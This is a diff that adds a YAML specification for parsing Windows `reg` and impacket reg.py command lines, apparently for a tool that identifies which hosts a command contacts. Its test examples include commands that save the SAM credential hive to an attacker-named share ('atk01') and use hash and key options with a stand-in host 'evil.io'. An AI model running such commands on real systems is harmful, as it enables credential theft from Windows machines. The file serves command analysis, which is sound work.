@@ -1,0 +1,34 @@
+names: [reg]
+# `reg <operation> \\computer\HKLM\…` acts on another machine's registry, and may save to or copy from another's. The image
+# gives the name to impacket's reg.py: a target spec, or a name alone after `-no-pass`, then the operation, whose `-o` is the
+# share the target writes to
+syntax: words
+options:
+  "-dc-ip": {kind: host, forms: [bare]}
+  "-target-ip": {kind: host, forms: [bare]}
+  "-hashes": {kind: credential, part: hash}
+  "-aesKey": {kind: credential}
+  "-port": {kind: setting}
+operands:
+  - {kind: host, forms: [target-spec], matches: {re: ".*@.*", dotall: true}}
+  - {kind: text}
+  - {kind: host, forms: [unc], repeat: true}
+variants:
+  - names: ["-no-pass"]
+    operands:
+      - {kind: text, matches: {re: ""}}
+      - {kind: host, forms: [bare], matches: {re: "[^@]*"}}
+      - {kind: host, forms: [target-spec], matches: {re: ".*@.*", dotall: true}}
+      - {kind: host, forms: [unc], repeat: true}
+examples:
+  - line: "reg -k -no-pass dc01 -dc-ip dc02 backup -o '\\\\atk01\\share'"
+    contacts: [dc01, dc02, atk01]
+  - line: "reg.exe query '\\\\dc01\\HKLM\\Software' /v x"
+    contacts: [dc01]
+  - line: "reg add //srv01/HKLM/Software/Policies /v Shadow /t REG_DWORD /d 2 /f"
+    contacts: [srv01]
+  - line: "reg save 'HKLM\\SAM' '\\\\atk01\\share\\sam'"
+    contacts: [atk01]
+  - line: "reg -hashes evil.io -aesKey evil.io -dc-ip dc02 -target-ip dc03 corp/u@dc01 save -keyName 'HKLM\\SAM' -o '\\\\atk01\\share'"
+    contacts: [dc01, dc02, dc03, atk01]
+    mentions: [evil.io]
